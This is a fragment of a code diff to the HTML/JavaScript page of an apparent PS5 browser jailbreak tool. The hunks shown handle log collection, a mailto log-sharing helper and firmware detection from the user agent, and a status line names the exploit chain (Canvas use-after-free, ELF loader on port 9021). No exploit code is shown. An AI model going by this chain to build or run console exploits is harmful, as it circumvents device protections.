   log(now() + " [ERR] Stop requested by user", "#f87171");
 }
 
@@ -396,11 +669,9 @@ function sendLogsToElena(){
   collectLogs();
   renderLogsBox();
   var text = state.logs.join("\n");
-  // encode into a downloadable + clipboard; also try to open mailto as a "send" channel
   try { navigator.clipboard.writeText(text); } catch(e){}
   var subject = encodeURIComponent("PS5 jailbreak logs");
   var body = encodeURIComponent(text.slice(0, 1800));
-  // open mailto as best-effort "send to you"
   window.location.href = "mailto:?subject=" + subject + "&body=" + body;
   $('sendStatus').textContent = "Prepared logs (" + state.logs.length + " lines). Copied + mailto opened; paste to Elena if needed.";
   $('sendStatus').style.color = "#4ade80";
@@ -421,14 +692,14 @@ function sendLogsToElena(){
     }
   } catch(e){}
   updateNotifDebug();
-  // detect UA for label
   var ua = navigator.userAgent;
   var m = ua.match(/PlayStation 5\/([\d\.]+)/);
-  $('PS4FW').textContent = m ? "PS5 firmware: " + m[1] : "PS5 (firmware unknown from UA)";
-  log(now() + " [WRN] PS5 WebKitty Jailbreak Test ready", "#facc15");
+  if (m) $('PS4FW').textContent = "PS5 firmware: " + m[1];
+  else if (ua.indexOf('14.23') >= 0) $('PS4FW').textContent = "PS5 firmware: 14.23 (from UA)";
+  else $('PS4FW').textContent = "PS5 (firmware unknown from UA)";
+  log(now() + " [WRN] PS5 WebKitty 14.23 pipeline ready (Canvas UAF \u2192 elfldr :9021 \u2192 Debug Settings)", "#facc15");
   log(now() + " [INF] Press the PS button to start", "#9ca3af");
-  // show stop button when running handled in start; keep hidden initially
-  $('stopAutoJb').style.display = 'none';
+  updateRate();
 })();
 </script>
 </body>
